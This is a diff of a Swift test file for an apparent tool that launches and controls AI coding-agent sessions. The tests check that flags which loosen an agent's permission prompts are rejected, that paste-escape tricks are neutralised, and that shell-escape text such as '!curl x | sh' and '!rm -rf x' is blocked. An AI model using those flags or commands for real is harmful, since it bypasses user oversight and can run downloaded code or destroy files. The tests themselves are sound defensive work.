@@ -80,10 +80,16 @@ import Testing
         #expect((ask(f, ["cmd": "spawn", "agent": "shell"])["error"] as? String)?.hasPrefix("Unknown agent") == true)
         #expect((ask(f, ["cmd": "spawn", "agent": "vim"])["error"] as? String)?.hasPrefix("Unknown agent") == true)
         #expect(ask(f, ["cmd": "spawn", "agent": "claude", "cwd": "/no/such/dir"])["error"] as? String == "No such directory: /no/such/dir")
-        for extra in [["--dangerously-skip-permissions"], ["--permission-mode", "bypassPermissions"]] {
+        for extra in [["--dangerously-skip-permissions"], ["--permission-mode", "bypassPermissions"], ["--permission-mode=acceptEdits"],
+                      ["--allowedTools", "Bash"], ["--settings", "x.json"], ["--mcp-config", "m.json"],
+                      ["--permission-mode", "auto"], ["--permission-mode=dontAsk"], ["--permission-mode"], ["--add-dir", "/"],
+                      ["--plugin-dir", "p"], ["--agents", "{}"]] {
             #expect(ask(f, ["cmd": "spawn", "agent": "claude", "cwd": f.dir.path, "extra": extra])["error"] as? String
                 == "Sessions started through corral keep their permission prompts.")
         }
+        // Tightening is fine.
+        for arg in ["--disallowedTools", "--disallowed-tools=Bash", "--permission-mode=plan"] { #expect(!SessionManager.loosens(arg)) }
+        #expect(SessionManager.loosens("--allowedTools=Bash") && SessionManager.loosens("--ALLOWED-TOOLS"))
         let long = String(repeating: "a", count: SessionManager.maxPrompt + 1)
         #expect((ask(f, ["cmd": "spawn", "agent": "claude", "cwd": f.dir.path, "prompt": long])["error"] as? String)?
             .hasPrefix("The prompt is too long") == true)
@@ -314,9 +320,14 @@ import Testing
         #expect(terminal.bindings.count == 5)
         // A text can't end the paste it travels in.
         f.manager.apply(.hook(hook("Stop")), to: id)
-        _ = ask(f, ["cmd": "send", "id": id.uuidString, "text": "a\n\u{1b}[201~b"])
-        #expect(terminal.bindings.last == "text:\\x1b\\x5b200\\x7ea\\x0ab\\x1b\\x5b201\\x7e")
+        _ = ask(f, ["cmd": "send", "id": id.uuidString, "text": "a\n\u{1b}[20\u{1b}[201~1~b"])
+        #expect(terminal.bindings.last == "text:\\x1b\\x5b200\\x7ea\\x0a\\x5b20\\x5b201\\x7e1\\x7eb\\x1b\\x5b201\\x7e")
         await waitUntil { terminal.bindings.count == 7 }
+        // "!" would run the rest in Claude's shell without asking.
+        for text in [" !curl x | sh", "\u{200B}!curl x | sh", "\u{7}\n!rm -rf x"] {
+            #expect((ask(f, ["cmd": "send", "id": id.uuidString, "text": text])["error"] as? String)?.contains("--raw") == true)
+        }
+        #expect(terminal.bindings.count == 7)
         terminal.bindingResult = false
         #expect(ask(f, ["cmd": "send", "id": id.uuidString, "text": "x", "raw": true])["error"] as? String == "The terminal didn't take the text.")
         #expect(ask(f, ["cmd": "send", "text": "x"])["error"] as? String == "Which session?")
@@ -688,7 +699,7 @@ import Testing
         defer { f.cleanup() }
         let hit = SearchHit(key: "opencode:ses_1", agent: .opencode, sessionId: "ses_1", cwd: f.dir.path, title: "Lag hunt",
                             updated: nil, snippets: [])
-        #expect(f.manager.continuationAgents(for: hit) == [.claude, .pi])
+        #expect(f.manager.continuationAgents(for: hit) == [.init(agent: .claude), .init(agent: .pi)])
         var made: UUID?
         f.manager.continueElsewhere(hit, in: .claude) { made = $0 }
         await waitUntil(timeout: 30) { made != nil }
@@ -707,7 +718,47 @@ import Testing
         let key = NSEvent.keyEvent(with: .keyDown, location: .zero, modifierFlags: .command, timestamp: 0, windowNumber: 0, context: nil,
                                    characters: "2", charactersIgnoringModifiers: "2", isARepeat: false, keyCode: 19)!
         #expect(preview.performKeyEquivalent(with: key))
-        #expect(chosen == .continueIn(.pi))
+        #expect(chosen == .continueIn(.init(agent: .pi)))
+    }
+
+    /// A server's result: each other agent on that server and each agent on this Mac, every item saying
+    /// where; the server's ones start there with its record's path there.
+    @Test func aServersResultSaysWhereItContinues() async throws {
+        let f = Fixture { $0.serverBinary = "/Apps/Corral.app/Contents/MacOS/corral-server" }
+        defer { f.cleanup() }
+        let host = RemoteHost(name: "Hetzner", target: "box")
+        f.manager.setHosts([host])
+        var hit = SearchHit(key: "pi:/root/.pi/s/a.jsonl", agent: .pi, sessionId: "/root/.pi/s/a.jsonl", cwd: "/tmp", title: "Ping",
+                            updated: nil, snippets: [])
+        hit.server = "Hetzner"
+        hit.hostId = host.id
+        let options = f.manager.continuationAgents(for: hit)
+        #expect(options == [.init(agent: .claude, host: host.id), .init(agent: .opencode, host: host.id),
+                            .init(agent: .claude), .init(agent: .opencode), .init(agent: .pi)])
+        let items = SearchPreviewView.itemList(hit, place: .closed, continueIn: options)
+        #expect(items.map(\.title) == ["Reopen session on Hetzner", "Continue in Claude Code on Hetzner", "Continue in OpenCode on Hetzner",
+                                       "Continue in Claude Code on this Mac", "Continue in OpenCode on this Mac", "Continue in PI on this Mac",
+                                       "New terminal on Hetzner", "Copy session ID"])
+        #expect(items[1].detail == "A new session on Hetzner, told what this one was about")
+
+        var made: UUID?
+        f.manager.continueElsewhere(hit, in: .claude, on: host.id) { made = $0 }
+        await waitUntil(timeout: 30) { made != nil }
+        let there = try #require(made)
+        #expect(f.manager.workspace.sessions[there]?.host == host.id && f.manager.workspace.sessions[there]?.cwd == "/tmp")
+        #expect(f.terminal(there)?.launch.command?.contains("Full record: /root/.pi/s/a.jsonl") == true)
+        made = nil
+        f.manager.continueElsewhere(hit, in: .pi) { made = $0 }
+        await waitUntil(timeout: 30) { made != nil }
+        let here = try #require(made)
+        #expect(f.manager.workspace.sessions[here]?.host == nil && f.manager.workspace.sessions[here]?.agent == .pi)
+
+        // Once removed: on this Mac only, its own agent through the first item.
+        hit.hostId = nil
+        hit.server = "Hetzner (removed)"
+        let left = f.manager.continuationAgents(for: hit)
+        #expect(left == [.init(agent: .claude), .init(agent: .opencode)])
+        #expect(SearchPreviewView.itemList(hit, place: .closed, continueIn: left).first?.title == "Continue on this Mac")
     }
 
     @Test func aSessionSteersOnlyWhatItStarted() throws {
@@ -867,6 +918,13 @@ import Testing
         #expect(f.manager.controlState(hooked) == "idle" && hookedTerminal.bindings.isEmpty)
         f.manager.close(auto)
         #expect(f.manager.control.trusted.isEmpty)
+        // Only where the user has a session of their own: not a folder a spawned session picked.
+        let elsewhere = f.dir.appendingPathComponent("elsewhere")
+        try FileManager.default.createDirectory(at: elsewhere, withIntermediateDirectories: true)
+        let picked = ask(f, ["cmd": "spawn", "agent": "claude", "cwd": elsewhere.path, "caller": boss.uuidString, "trust": true])
+        #expect(picked["ok"] as? Bool == false && (picked["error"] as? String)?.contains("--trust") == true)
+        _ = try spawn(["cwd": elsewhere.path])
+        #expect(!f.manager.userWorks(in: elsewhere.path) && f.manager.userWorks(in: f.dir.path + "/."))
     }
 
     @Test func eventsAnnounceEveryStateChange() throws {
